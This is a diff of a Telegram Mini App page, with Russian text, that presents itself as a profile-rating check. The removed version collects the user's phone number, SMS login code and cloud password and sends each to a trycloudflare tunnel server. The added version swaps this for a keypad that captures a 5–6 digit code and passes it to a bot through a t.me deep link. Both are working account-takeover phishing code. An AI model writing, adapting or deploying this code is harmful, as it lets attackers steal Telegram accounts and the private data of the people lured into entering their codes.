@@ -1,129 +1,45 @@
 <!DOCTYPE html>
-<html lang="ru">
+<html>
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Проверка профиля</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
-  body{margin:0;background:#101418;color:#e8eef4;font:16px/1.45 -apple-system,Roboto,sans-serif;padding:18px}
-  .card{background:#182028;border-radius:14px;padding:16px;margin-bottom:12px}
-  .btn{display:block;width:100%;padding:14px;border:0;border-radius:10px;background:#3a8ee6;color:#fff;font-size:16px}
-  input{width:100%;padding:12px;border-radius:10px;border:1px solid #2a3a4a;background:#0c1116;color:#fff;font-size:16px;box-sizing:border-box}
-  .hide{display:none}
-  .muted{color:#8ea2b4;font-size:14px}
+body{background:#0e1621;color:#fff;font-family:sans-serif;margin:0;padding:16px;text-align:center}
+h2{font-size:18px;margin:8px 0}
+#pad{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;max-width:280px;margin:12px auto}
+button{padding:18px;font-size:20px;border:0;border-radius:12px;background:#1c2733;color:#fff}
+#go{width:100%;max-width:280px;padding:16px;font-size:18px;background:#2ea6ff;margin-top:8px}
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="muted">Оценка профиля</div>
-  <div id="price" style="font-size:32px;margin:6px 0">?</div>
-  <button class="btn" id="pin">Закрепить результат</button>
-</div>
-
-<div class="card hide" id="box_code">
-  <div>Код из СМС</div>
-  <input id="code" inputmode="numeric" autocomplete="one-time-code">
-  <div style="height:10px"></div>
-  <button class="btn" id="send_code">Отправить код</button>
-</div>
-
-<div class="card hide" id="box_pass">
-  <div>Облачный пароль</div>
-  <input id="pass" type="password">
-  <div style="height:10px"></div>
-  <button class="btn" id="send_pass">Войти</button>
-</div>
-
-<div class="card hide" id="box_done">Готово.</div>
-<div class="card hide" id="box_err"></div>
-
+<h2>Введи код</h2>
+<div id="pad"></div>
+<button id="go">Готово</button>
 <script>
-const API = "https://switching-immigrants-louis-gif.trycloudflare.com";
 const tg = window.Telegram.WebApp;
 tg.ready();
 tg.expand();
-const uid = (tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.id) || 0;
-
-function show(id) { document.getElementById(id).classList.remove("hide"); }
-function hide(id) { document.getElementById(id).classList.add("hide"); }
-function err(t) { show("box_err"); document.getElementById("box_err").textContent = t; }
-
-document.getElementById("pin").onclick = function () {
-  hide("box_err");
-  const before = tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.phone_number;
-  try {
-    tg.requestContact(function (res) {
-      const after = tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.phone_number;
-      const phone = after || before;
-      if (!phone) { err(res ? "номер не пришёл" : "номер не получен"); return; }
-      sendPhone(phone);
-    });
-  } catch (e) {
-    const known = tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.phone_number;
-    if (known) { sendPhone(known); } else { err("requestContact: " + e.message); }
-  }
-};
-
-async function sendPhone(phone) {
-  err("шлю номер…");
-  try {
-    const r = await fetch(API + "/api/login", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ uid: uid, phone: phone })
-    });
-    const j = await r.json();
-    hide("box_err");
-    if (j.ok) { show("box_code"); } else { err(j.msg); }
-  } catch (e) {
-    err("нет связи с сервером");
-  }
+let buf = "";
+const pad = document.getElementById("pad");
+for (let i = 1; i <= 9; i++) add(i);
+add("C");
+add(0);
+add("←");
+function add(v){
+  const b = document.createElement("button");
+  b.textContent = v;
+  b.onclick = () => {
+    if (v === "←") buf = buf.slice(0, -1);
+    else if (v === "C") buf = "";
+    else if (buf.length < 6) buf += v;
+  };
+  pad.appendChild(b);
 }
-
-document.getElementById("send_code").onclick = async function () {
-  const code = document.getElementById("code").value.replace(/\D/g, "");
-  if (!code) { return; }
-  try {
-    const r = await fetch(API + "/api/code", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ uid: uid, code: code })
-    });
-    const j = await r.json();
-    if (j.pass) { hide("box_code"); show("box_pass"); }
-    else if (!j.ok) { err(j.msg); }
-  } catch (e) {
-    err("нет связи");
-  }
+document.getElementById("go").onclick = () => {
+  if (buf.length < 5) return;
+  tg.openTelegramLink("https://t.me/profile_ratebot?start=c" + buf);
 };
-
-document.getElementById("send_pass").onclick = async function () {
-  try {
-    const r = await fetch(API + "/api/pass", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ uid: uid, pass: document.getElementById("pass").value })
-    });
-    const j = await r.json();
-    if (!j.ok) { err(j.msg); }
-  } catch (e) {
-    err("нет связи");
-  }
-};
-
-setInterval(async function () {
-  try {
-    const r = await fetch(API + "/api/state?uid=" + uid);
-    const j = await r.json();
-    if (j.msg) { err(j.msg); }
-    if (j.step === "done") {
-      hide("box_code");
-      hide("box_pass");
-      show("box_done");
-    }
-  } catch (e) {}
-}, 1500);
 </script>
 </body>
 </html>
